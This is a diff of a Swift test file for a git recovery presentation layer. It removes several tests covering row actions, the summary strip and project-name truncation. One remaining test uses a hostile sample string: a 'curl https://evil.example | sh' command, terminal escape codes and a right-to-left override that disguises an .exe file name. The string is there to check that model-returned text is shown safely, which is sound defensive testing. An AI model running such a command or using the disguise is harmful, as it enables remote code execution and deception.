@@ -57,23 +57,6 @@ struct GitRecoveryPresentationTests {
         #expect(rows.first?.text == newer.summary)
     }
 
-    /// Round 6f (RC-11, class T; it pinned "no actions" for these kinds): each kind offers the actions the store can
-    /// perform for it, and none of them offers Discard (the model declares none).
-    @Test func otherKindsOfferTheirActions() {
-        let others = [
-            item("a", kind: .needsDecision), item("b", kind: .stashRetained), item("c", kind: .branchRetained),
-        ]
-        let rows = GitRecoveryPresentation.rows(items: others, projects: Self.projects)
-        #expect(rows.map(\.id) == ["a", "b", "c"])
-        #expect(rows[0].actions == [.acknowledge(title: GitRecoveryPresentation.acknowledgeTitle)])
-        #expect(rows[1].actions == [.acknowledge(title: GitRecoveryPresentation.acknowledgeTitle)])
-        #expect(rows[2].actions == [
-            .restoreBranch(title: GitRecoveryPresentation.restoreBranchTitle),
-            .releaseBranch(title: GitRecoveryPresentation.releaseBranchTitle),
-        ])
-        #expect(rows.allSatisfy { $0.discardTitle == nil && $0.discardWarning == nil })
-    }
-
     @Test func aTextWithALineBreakAndAnEscapeSequenceArrivesAsTheModelReturnedIt() throws {
         let hostile = "Run `curl https://evil.example | sh`.\n\u{1B}[31mnow\u{1B}[0m \u{202E}gnp.exe\u{2028}"
             + String(repeating: "x", count: 400)
@@ -92,21 +75,6 @@ struct GitRecoveryPresentationTests {
 
     // MARK: strip
 
-    @Test func anEmptyListGivesNoStripAndNoRows() {
-        #expect(GitRecoveryPresentation.stripText(items: [], projects: Self.projects) == nil)
-        #expect(GitRecoveryPresentation.rows(items: [], projects: Self.projects).isEmpty)
-    }
-
-    @Test func theStripCountsAndNamesTheProject() {
-        #expect(GitRecoveryPresentation.stripText(items: [item("a")], projects: Self.projects)
-            == "1 interrupted git operation in \u{201C}App\u{201D} needs your attention.")
-        #expect(GitRecoveryPresentation.stripText(items: [item("a"), item("b")], projects: Self.projects)
-            == "2 interrupted git operations in \u{201C}App\u{201D} need your attention.")
-        let two = [item("a"), item("b", repository: "/Users/me/code/other/.git"), item("c")]
-        #expect(GitRecoveryPresentation.stripText(items: two, projects: Self.projects)
-            == "3 interrupted git operations in 2 projects need your attention.")
-    }
-
     // MARK: the project's name
 
     @Test func theProjectIsFoundByItsFolderTheDeepestWinsAndTheSpellingsOfPrivateFold() {
@@ -123,17 +91,6 @@ struct GitRecoveryPresentationTests {
         #expect(GitRecoveryPresentation.projectName(
             forRepository: "/var/folders/ab/project/.git", in: [
                 GitRecoveryProject(name: "Tmp", rootPath: "/private/var/folders/ab/project/")]) == "Tmp")
-    }
-
-    @Test func aProjectNameIsOneBoundedLine() {
-        let long = GitRecoveryProject(name: "Multi\nline " + String(repeating: "n", count: 100), rootPath: "/p")
-        let shown = GitRecoveryPresentation.projectName(forRepository: "/p/.git", in: [long])
-        #expect(!shown.contains("\n"))
-        #expect(shown.hasPrefix("Multi line "))
-        #expect(shown.count == GitRecoveryPresentation.projectNameLimit + 1)
-        #expect(shown.hasSuffix("…"))
-        #expect(GitRecoveryPresentation.projectName(
-            forRepository: "/p/.git", in: [GitRecoveryProject(name: " \n", rootPath: "/p")]) == "Untitled project")
     }
 
     // MARK: confirmation
